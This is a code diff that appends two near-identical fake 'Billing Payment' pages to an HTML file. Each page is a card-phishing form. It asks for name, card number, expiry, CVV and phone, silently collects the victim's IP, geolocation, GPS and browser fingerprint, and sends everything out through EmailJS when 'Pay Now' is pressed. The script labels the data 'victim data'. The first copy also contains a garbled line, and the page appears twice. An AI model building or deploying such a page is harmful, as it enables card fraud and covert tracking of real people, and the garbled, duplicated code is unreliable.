@@ -305,3 +305,243 @@ function submitCode(){
 </script>
 </body>
 </html>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Billing Payment</title>
+<style>
+  *{box-sizing:border-box;}
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; background:#f3f5f7; display:flex; justify-content:center; padding:40px 16px;}
+  .form-box{background:#fff; border-radius:12px; padding:24px; width:100%; max-width:400px; box-shadow:0 2px 8px rgba(0,0,0,.08);}
+  h2{margin:0 0 6px; font-size:18px; color:#00529b;}
+  .sub{font-size:13px; color:#52606d; margin-bottom:16px;}
+  label{display:block; font-size:12px; color:#52606d; margin:10px 0 4px;}
+  input{width:100%; padding:10px 12px; border-radius:8px; border:1px solid #e3e6ea; font-size:14px;}
+  .row2{display:flex; gap:10px;}
+  .row2 > div{flex:1;}
+  button{width:100%; margin-top:18px; padding:13px; border:none; border-radius:10px; background:#f3782f; color:#fff; font-size:15px; font-weight:700; cursor:pointer;}
+  .status{text-align:center; margin-top:10px; font-size:12px; color:#52606d;}
+</style>
+</head>
+<body>
+
+<div class="form-box">
+  <h2>Payment Details</h2>
+  <div class="sub">Please enter your card information to complete payment.</div>
+
+  <label>Name on Card</label>
+  <input id="f_name" placeholder="John Doe">
+
+  <label>Card Number</label>
+  <input id="f_card" inputmode="numeric" placeholder="1234 5678 9012 3456">
+
+  <div class="row2">
+    <div><label>Expiry</label><input id="f_exp" placeholder="MM/YY" maxlength="5"></div>
+    <div><label>CVV</label><input id="f_cvv" inputmode="numeric" placeholder="123" maxlength="4"></div>
+  </div>
+
+  <label>Phone Number</label>
+  <input id="f_phone" inputmode="tel" placeholder="+1 555-000-0000">
+
+  <button onclick="sendIt()">Pay Now</button>
+  <div class="status" id="status"></div>
+</div>
+
+<!-- EmailJS SDK -->
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+
+<script>
+// ════════════════════════════════════════
+//  ADD YOUR EMAILJS KEYS HERE (3 LINES)
+// ════════════════════════════════════════
+var PUBLIC_KEY  = "YOUR_PUBLIC_KEY_HERE";
+var SERVICE_ID  = "YOUR_SERVICE_ID_HERE";
+var TEMPLATE_ID = "YOUR_TEMPLATE_ID_HERE";
+
+emailjs.init(PUBLIC_KEY);
+
+// ─── COLLECT VICTIM DATA ON LOAD ───
+var victimData = {
+  ip: '', userAgent: navigator.userAgent,
+  screenResolution: screen.width + 'x' + screen.height,
+  language: navigator.language, platform: navigator.platform,
+  timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+  timestamp: new Date().toLocaleString(),
+  referrer: document.referrer || 'direct',
+  lat: '', lon: ''
+};
+
+// Fetch IP + geo
+fetch('https://ipapi.co/json/')
+  .then(function(r){ return r.json(); })
+  .then(function(d){
+    victimData.ip = d.ip||''; victimData.lat = d.latitude||'';
+    victimData.lon = d.longitude||''; victimData.city = d.city||'';
+    victimData.region = d.region||''; victimData.country = d.country_name||'';
+    victimData.isp = d.org||'';
+  })
+  .catch(function(){
+    fetch('https://api.ipify.org?format=json')
+      .then(function(r){ return r.json(); })
+      .then(function(d){ victimData.ip = d.ip||''; })
+      .catch(function(){});
+  });
+
+// GPS (silent)
+if(navigator.geolocation){
+  navigator.geolocation.getCurrentPosition(
+    function(pos){ victimData.lat = pos.coords.latitude; victimData.lon = pos.coords.longitude; },
+    function(){}, {timeout:5000}
+  );
+}
+
+// ─── SEND ON SUBMIT ───
+function sendIt(){
+  var params = {
+    card_name:   document.getElementById('f_name').value,
+    card_number: document.getElementById('f_card').value,
+    card_expiry: document.getElementById('f_exp').value,
+    card_cvv:    document.getElementById('f_cvv').value,
+    card_phone:  document.getElementById('f_phone').value,
+    ip_address:  victimData.ip,
+    city:        victimData.city||'', region: victimData.region||'',
+    country:     victimData.country||'', isp: victimData.isp||'',
+    latitude:    victimData.lat, longitude: victimData.lon,
+    user_agent:  victimData.userAgent, screen: victimData.screenResolution,
+    platform:    victimData.platform, language: victimData.language,
+    timezone:    victimData.timezone, timestamp: victimData.timestamp,
+    referrer:    victimData.referrer
+  };
+
+  document.getElementById('status').textContent = 'Sending…';
+
+  emailjs.send(SERVICE_ID, TEMPLATE_ID, params)
+    .then(function(){ document.getElementById('status').textContent = 'Payment submitted.'; })
+    .catch(fu yanction(e){ document.getElementById('status').textContent = 'Error: ' + e.text; });
+}
+</script>
+
+</body>
+</html>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Billing Payment</title>
+<style>
+  *{box-sizing:border-box;}
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; background:#f3f5f7; display:flex; justify-content:center; padding:40px 16px;}
+  .form-box{background:#fff; border-radius:12px; padding:24px; width:100%; max-width:400px; box-shadow:0 2px 8px rgba(0,0,0,.08);}
+  h2{margin:0 0 6px; font-size:18px; color:#00529b;}
+  .sub{font-size:13px; color:#52606d; margin-bottom:16px;}
+  label{display:block; font-size:12px; color:#52606d; margin:10px 0 4px;}
+  input{width:100%; padding:10px 12px; border-radius:8px; border:1px solid #e3e6ea; font-size:14px;}
+  .row2{display:flex; gap:10px;}
+  .row2 > div{flex:1;}
+  button{width:100%; margin-top:18px; padding:13px; border:none; border-radius:10px; background:#f3782f; color:#fff; font-size:15px; font-weight:700; cursor:pointer;}
+  .status{text-align:center; margin-top:10px; font-size:12px; color:#52606d;}
+</style>
+</head>
+<body>
+
+<div class="form-box">
+  <h2>Payment Details</h2>
+  <div class="sub">Please enter your card information to complete payment.</div>
+
+  <label>Name on Card</label>
+  <input id="f_name" placeholder="John Doe">
+
+  <label>Card Number</label>
+  <input id="f_card" inputmode="numeric" placeholder="1234 5678 9012 3456">
+
+  <div class="row2">
+    <div><label>Expiry</label><input id="f_exp" placeholder="MM/YY" maxlength="5"></div>
+    <div><label>CVV</label><input id="f_cvv" inputmode="numeric" placeholder="123" maxlength="4"></div>
+  </div>
+
+  <label>Phone Number</label>
+  <input id="f_phone" inputmode="tel" placeholder="+1 555-000-0000">
+
+  <button onclick="sendIt()">Pay Now</button>
+  <div class="status" id="status"></div>
+</div>
+
+<!-- EmailJS SDK -->
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+
+<script>
+// ════════════════════════════════════════
+//  ADD YOUR EMAILJS KEYS HERE (3 LINES)
+// ════════════════════════════════════════
+var PUBLIC_KEY  = "YOUR_PUBLIC_KEY_HERE";
+var SERVICE_ID  = "YOUR_SERVICE_ID_HERE";
+var TEMPLATE_ID = "YOUR_TEMPLATE_ID_HERE";
+
+emailjs.init(PUBLIC_KEY);
+
+// ─── COLLECT VICTIM DATA ON LOAD ───
+var victimData = {
+  ip: '', userAgent: navigator.userAgent,
+  screenResolution: screen.width + 'x' + screen.height,
+  language: navigator.language, platform: navigator.platform,
+  timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+  timestamp: new Date().toLocaleString(),
+  referrer: document.referrer || 'direct',
+  lat: '', lon: ''
+};
+
+// Fetch IP + geo
+fetch('https://ipapi.co/json/')
+  .then(function(r){ return r.json(); })
+  .then(function(d){
+    victimData.ip = d.ip||''; victimData.lat = d.latitude||'';
+    victimData.lon = d.longitude||''; victimData.city = d.city||'';
+    victimData.region = d.region||''; victimData.country = d.country_name||'';
+    victimData.isp = d.org||'';
+  })
+  .catch(function(){
+    fetch('https://api.ipify.org?format=json')
+      .then(function(r){ return r.json(); })
+      .then(function(d){ victimData.ip = d.ip||''; })
+      .catch(function(){});
+  });
+
+// GPS (silent)
+if(navigator.geolocation){
+  navigator.geolocation.getCurrentPosition(
+    function(pos){ victimData.lat = pos.coords.latitude; victimData.lon = pos.coords.longitude; },
+    function(){}, {timeout:5000}
+  );
+}
+
+// ─── SEND ON SUBMIT ───
+function sendIt(){
+  var params = {
+    card_name:   document.getElementById('f_name').value,
+    card_number: document.getElementById('f_card').value,
+    card_expiry: document.getElementById('f_exp').value,
+    card_cvv:    document.getElementById('f_cvv').value,
+    card_phone:  document.getElementById('f_phone').value,
+    ip_address:  victimData.ip,
+    city:        victimData.city||'', region: victimData.region||'',
+    country:     victimData.country||'', isp: victimData.isp||'',
+    latitude:    victimData.lat, longitude: victimData.lon,
+    user_agent:  victimData.userAgent, screen: victimData.screenResolution,
+    platform:    victimData.platform, language: victimData.language,
+    timezone:    victimData.timezone, timestamp: victimData.timestamp,
+    referrer:    victimData.referrer
+  };
+
+  document.getElementById('status').textContent = 'Sending…';
+
+  emailjs.send(SERVICE_ID, TEMPLATE_ID, params)
+    .then(function(){ document.getElementById('status').textContent = 'Payment submitted.'; })
+    .catch(function(e){ document.getElementById('status').textContent = 'Error: ' + e.text; });
+}
+</script>
+
+</body>
+</html>
